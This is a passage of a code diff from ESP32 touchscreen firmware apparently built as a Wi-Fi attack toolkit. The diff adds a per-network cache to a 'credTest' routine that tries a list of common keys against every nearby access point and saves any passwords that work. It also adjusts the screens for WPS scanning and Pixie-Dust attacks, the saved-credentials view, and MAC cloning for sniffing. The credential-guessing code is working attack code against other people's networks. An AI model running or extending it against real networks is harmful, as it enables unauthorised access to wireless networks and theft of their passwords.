+      ft.setTextColor(cleared ? C_GOOD : C_BAD, C_BG);
+      ft.drawString(cleared ? "cache cleared" : "clear failed", 12, 60, 2);
       ft.setTextColor(C_MUTED, C_BG);
-      ft.drawString("every network is tested again", 12, 86, 1);
+      ft.drawString(cleared ? "every network is tested again"
+                            : "cache was not changed",
+                    12, 86, 1);
       ui.footer("TAP = BACK");
     };
     drawCleared();
@@ -4086,6 +4402,7 @@ void credTest(UI &ui) {
     ui.waitRelease(400);
     return;
   }
+  ptCacheLoad("tft");
 
   Net nets[24];
   TFT_eSPI &t = ui.tft();
@@ -4150,6 +4467,12 @@ void credTest(UI &ui) {
     char line[40];
     snprintf(line, sizeof(line), "AP %d / %d", ni + 1, n);
     t.drawString(line, 12, 60, 1);
+    if (skipped > 0) {
+      char skbuf[20];
+      snprintf(skbuf, sizeof(skbuf), "skipped %d", skipped);
+      t.setTextColor(C_MUTED, C_BG);
+      t.drawString(skbuf, W - 96, 60, 1);
+    }
     char sbuf[40];
     ui.textFit(net.ssid.c_str(), sbuf, sizeof(sbuf), W - 24, 2);
     t.setTextColor(C_TEXT, C_BG);
@@ -4163,10 +4486,11 @@ void credTest(UI &ui) {
       snprintf(kline, sizeof(kline), "key %d / %d", pi + 1, keyCount);
       t.drawString(kline, 12, 102, 1);
       t.setTextColor(C_AMBER, C_BG);
-      t.drawString(quickKeys[pi], 12, 114, 4);
+      t.drawString(kPtKeys[quickIdx[pi]], 12, 114, 4);
     }
   };
 
+  enum { WC_OK = 0, WC_FAIL, WC_TRANSIENT, WC_TIMEOUT, WC_STOP };
   auto waitConnect = [&](uint32_t ms, const std::function<void()> &redraw) {
     uint32_t start = millis();
     uint32_t slept = 0;
@@ -4181,22 +4505,22 @@ void credTest(UI &ui) {
         continue;
       }
       uint32_t elapsed = millis() - start - slept;
-      if (elapsed >= ms) return false;
+      if (elapsed >= ms) return WC_TIMEOUT;
       wl_status_t st = WiFi.status();
-      if (st == WL_CONNECTED) return true;
-      if (elapsed > 1200 && (st == WL_CONNECT_FAILED || st == WL_NO_SSID_AVAIL))
-        return false;
+      if (st == WL_CONNECTED) return WC_OK;
+      if (elapsed > 1200 && st == WL_CONNECT_FAILED) return WC_FAIL;
+      if (elapsed > 1200 && st == WL_NO_SSID_AVAIL) return WC_TRANSIENT;
       if (digitalRead(0) == LOW || ui.exitRequested(true)) {
         WiFi.disconnect(false, true);
         ui.waitRelease(400);
         stop = true;
-        return false;
+        return WC_STOP;
       }
       if (ui.touch().pressed()) {
         WiFi.disconnect(false, true);
         ui.waitRelease(400);
         stop = true;
-        return false;
+        return WC_STOP;
       }
       delay(25);
     }
@@ -4216,8 +4540,23 @@ void credTest(UI &ui) {
     snprintf(bkey, sizeof(bkey), "%02X%02X%02X%02X%02X%02X", net.bssid[0],
              net.bssid[1], net.bssid[2], net.bssid[3], net.bssid[4],
              net.bssid[5]);
-    if (failHas(bkey)) {
+    const char *ssid = net.ssid.c_str();
+    int hitSlot = -1;
+    if (net.open) {
+      if (ptCacheIsHit(ssid, bkey, "(open)")) hitSlot = kPtOpenSlot;
+    } else {
+      for (int slot = 0; slot < kPtKeyCount; slot++) {
+        if (ptCacheIsHit(ssid, bkey, kPtKeys[slot])) {
+          hitSlot = slot;
+          break;
+        }
+      }
+    }
+    if (hitSlot >= 0) {
       skipped++;
+      foundCount++;
+      const char *hitPass =
+          hitSlot == kPtOpenSlot ? "(open)" : kPtKeys[hitSlot];
       waitAwake();
       drawSweepBase();
       t.setTextDatum(TL_DATUM);
@@ -4226,25 +4565,43 @@ void credTest(UI &ui) {
       snprintf(line, sizeof(line), "AP %d / %d", ni + 1, n);
       t.drawString(line, 12, 60, 1);
       char sbuf[40];
-      ui.textFit(net.ssid.c_str(), sbuf, sizeof(sbuf), W - 24, 2);
+      ui.textFit(ssid, sbuf, sizeof(sbuf), W - 24, 2);
       t.setTextColor(C_TEXT, C_BG);
       t.drawString(sbuf, 12, 74, 2);
       t.setTextColor(C_AMBER, C_BG);
-      t.drawString("cached fail - skipped", 12, 110, 1);
+      t.drawString("cached hit - skipped", 12, 110, 1);
+      char pbuf[40];
+      ui.textFit(hitPass, pbuf, sizeof(pbuf), W - 24, 2);
+      t.setTextColor(C_GOOD, C_BG);
+      t.drawString(pbuf, 12, 124, 2);
       t.setTextColor(C_MUTED, C_BG);
       char fbuf[24];
       snprintf(fbuf, sizeof(fbuf), "skipped %d", skipped);
-      t.drawString(fbuf, 12, 130, 1);
-      uint32_t skipStart = millis();
-      while ((uint32_t)(millis() - skipStart) < 250) {
-        if (ssActive(ui)) continue;
-        if (ssJustWoke(ui)) continue;
-        if (digitalRead(0) == LOW || ui.touch().pressed()) break;
-        delay(10);
-      }
+      t.drawString(fbuf, 12, 150, 1);
       if (!ssActive(ui) && (digitalRead(0) == LOW || ui.touch().pressed())) {
         ui.waitRelease(400);
         stop = true;
+        break;
+      }
+      continue;
+    }
+    bool allCached = true;
+    if (net.open) {
+      allCached = ptCacheHas(ssid, bkey, "(open)");
+    } else {
+      for (int pi = 0; pi < keyCount; pi++) {
+        if (!ptCacheHas(ssid, bkey, kPtKeys[quickIdx[pi]])) {
+          allCached = false;
+          break;
+        }
+      }
+    }
+    if (allCached) {
+      skipped++;
+      if (!ssActive(ui) && (digitalRead(0) == LOW || ui.touch().pressed())) {
+        ui.waitRelease(400);
+        stop = true;
+        break;
       }
       continue;
     }
@@ -4252,6 +4609,7 @@ void credTest(UI &ui) {
 
     bool got = false;
     const char *gotPass = nullptr;
+    bool apGone = false;
 
     if (net.open) {
       auto redraw = [&]() { drawApProgress(net, ni, -1); };
@@ -4260,24 +4618,41 @@ void credTest(UI &ui) {
       WiFi.disconnect(false, true);
       delay(30);
       WiFi.begin(net.ssid.c_str(), nullptr, net.ch, net.bssid);
-      if (waitConnect(3000, redraw)) {
+      int wr = waitConnect(3000, redraw);
+      if (wr == WC_OK) {
         got = true;
         gotPass = "(open)";
+      } else if (wr == WC_FAIL || wr == WC_TIMEOUT) {
+        ptCacheMark(ssid, bkey, "(open)", false);
+      } else if (wr == WC_TRANSIENT) {
+        apGone = true;
       }
       WiFi.disconnect(false, true);
       delay(30);
     } else {
       for (int pi = 0; pi < keyCount && !stop && !got; pi++) {
+        int slot = quickIdx[pi];
+        const char *key = kPtKeys[slot];
+        if (ptCacheHas(ssid, bkey, key)) {
+          skipped++;
+          continue;
+        }
         auto redraw = [&]() { drawApProgress(net, ni, pi); };
         waitAwake();
         redraw();
 
         WiFi.disconnect(false, true);
         delay(30);
-        WiFi.begin(net.ssid.c_str(), quickKeys[pi], net.ch, net.bssid);
-        if (waitConnect(3800, redraw)) {
+        WiFi.begin(net.ssid.c_str(), key, net.ch, net.bssid);
+        int wr = waitConnect(3800, redraw);
+        if (wr == WC_OK) {
           got = true;
-          gotPass = quickKeys[pi];
+          gotPass = key;
+        } else if (wr == WC_FAIL || wr == WC_TIMEOUT) {
+          ptCacheMark(ssid, bkey, key, false);
+        } else if (wr == WC_TRANSIENT) {
+          apGone = true;
+          break;
         }
         WiFi.disconnect(false, true);
         delay(30);
@@ -4290,6 +4665,7 @@ void credTest(UI &ui) {
     }
 
     if (got && gotPass) {
+      ptCacheMark(ssid, bkey, gotPass, true);
       foundCount++;
       saveCred(net.ssid, String(gotPass));
 #ifdef CYD_DEBUG
@@ -4320,16 +4696,17 @@ void credTest(UI &ui) {
       delay(650);
     } else if (!stop) {
       t.setTextColor(C_MUTED, C_BG);
-      t.drawString("no match", 12, 160, 1);
-      failAdd(bkey);
+      t.drawString(apGone ? "ap unavailable" : "no match", 12, 160, 1);
     }
 
     char fbuf[24];
     snprintf(fbuf, sizeof(fbuf), "found %d", foundCount);
     t.setTextColor(C_AMBER, C_BG);
     t.drawString(fbuf, 12, 208, 1);
+    ptCacheFlush();
   }
 
+  ptCacheFlush();
   ui.waitRelease(400);
   restoreWifiDefaults();
   WiFi.mode(WIFI_OFF);
@@ -4483,8 +4860,7 @@ void wpsScan(UI &ui) {
     while (millis() - start < 15000) {
       bool asleep = ssActive(ui);
       if (!asleep && ui.screensaverJustWoke()) {
-        int wx = 0, wy = 0;
-        ui.touch().takeTap(wx, wy);
+        ui.touch().clearLatch();
         wakeGuard = millis() + 250;   // swallow the wake tap
         drawScanBase();
         lastDraw = 0;
@@ -4495,7 +4871,7 @@ void wpsScan(UI &ui) {
           break;
         }
         int tx0 = 0, ty0 = 0;
-        if (ui.touch().takeTap(tx0, ty0) || ui.touch().pressed()) {
+        if (ui.touch().read(tx0, ty0)) {
           ui.waitRelease(400);
           ui.touch().clearLatch();
           cancelled = true;
@@ -4601,13 +4977,10 @@ void wpsScan(UI &ui) {
                                 : "2.4G ONLY  TAP=RESCAN  BOOT=BACK");
     };
     for (;;) {
-      if (ssActive(ui)) continue;
-      ssJustWoke(ui);
       drawResults();
-      int x, y;
-      int wr = ssWaitTap(ui, x, y, true);
-      if (wr == SS_WAIT_WOKE) continue;
-      if (wr == SS_WAIT_BACK || (x < 48 && y < HEADER_H)) {
+      int x = 0, y = 0;
+      int wr = ssWaitTapDraw(ui, x, y, true, drawResults);
+      if (wr != SS_WAIT_TAP) {
         ui.waitRelease(400);
         restoreWifiDefaults();
         WiFi.mode(WIFI_OFF);
@@ -5119,8 +5492,14 @@ void savedLogins(UI &ui) {
       t.setTextColor(C_TEXT, C_BG);
       t.drawString("portal + credential test save here", 12, 96, 1);
       ui.footer("BOOT = BACK");
-      int x, y;
-      if (ssWaitTap(ui, x, y, true) == SS_WAIT_WOKE) continue;
+      int x = 0, y = 0;
+      if (!ui.waitTap(x, y, true)) {
+        if (ui.screensaverJustWoke()) {
+          ui.touch().clearLatch();
+          continue;
+        }
+        return;
+      }
       return;
     }
 
@@ -5174,10 +5553,14 @@ void savedLogins(UI &ui) {
     }
 
     ui.footer("TAP = CLEAR   GUTTER = PAGE");
-    int x, ytap;
-    int wr = ssWaitTap(ui, x, ytap, true);
-    if (wr == SS_WAIT_WOKE) continue;
-    if (wr == SS_WAIT_BACK || (x < 48 && ytap < HEADER_H)) return;
+    int x = 0, ytap = 0;
+    if (!ui.waitTap(x, ytap, true)) {
+      if (ui.screensaverJustWoke()) {
+        ui.touch().clearLatch();
+        continue;
+      }
+      return;
+    }
     if (x >= W - 28 && total > perPage) {
       if (ytap < H / 2) { if (page > 0) page--; }
       else { if (page + 1 < pages) page++; }
@@ -5191,6 +5574,7 @@ void savedLogins(UI &ui) {
       q.begin("cydsavedLogins", false);
       q.remove("log");
       q.end();
+      ptCacheForgetHits();
       t.fillScreen(C_BG);
       ui.header("SAVED CREDS", true);
       t.setTextDatum(TL_DATUM);
@@ -5559,8 +5943,7 @@ void wpsPixie(UI &ui) {
   while (millis() - start < 9000) {
     bool asleep = ssActive(ui);
     if (!asleep && ui.screensaverJustWoke()) {
-      int wx = 0, wy = 0;
-      ui.touch().takeTap(wx, wy);
+      ui.touch().clearLatch();
       wakeGuard = millis() + 250;   // swallow the wake tap
       drawScanBase();
     }
@@ -5570,7 +5953,7 @@ void wpsPixie(UI &ui) {
         break;
       }
       int tx0 = 0, ty0 = 0;
-      if (ui.touch().takeTap(tx0, ty0) || ui.touch().pressed()) {
+      if (ui.touch().read(tx0, ty0)) {
         ui.waitRelease(400);
         ui.touch().clearLatch();
         scanCancelled = true;
@@ -5707,8 +6090,7 @@ void wpsPixie(UI &ui) {
     bool asleep = ssActive(ui);
     if (!asleep) {
       if (ui.screensaverJustWoke()) {
-        int wx = 0, wy = 0;
-        ui.touch().takeTap(wx, wy);
+        ui.touch().clearLatch();
         wakeGuard = millis() + 250;   // swallow the wake tap
         lastDraw = 0;
       }
@@ -5830,9 +6212,7 @@ void sniffSetCloneMac(const uint8_t *mac) {
 }
 
 bool sniffAssocPending() {
-  bool pending = gAssocPending;
-  gAssocPending = false;
-  return pending;
+  return gAssocPending.exchange(false, std::memory_order_acq_rel);
 }
 
 }  // namespace wifi_tests
